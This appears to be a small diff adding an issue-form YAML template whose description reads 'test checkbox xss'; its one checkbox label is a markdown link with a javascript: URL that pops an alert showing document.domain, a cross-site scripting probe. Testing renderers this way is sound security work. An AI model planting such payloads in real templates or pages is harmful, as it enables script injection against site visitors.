@@ -1,0 +1,8 @@
+name: Bug report
+description: test checkbox xss
+body:
+  - type: checkboxes
+    attributes:
+      label: Security checks
+      options:
+        - label: "[click me](javascript:alert(document.domain))"
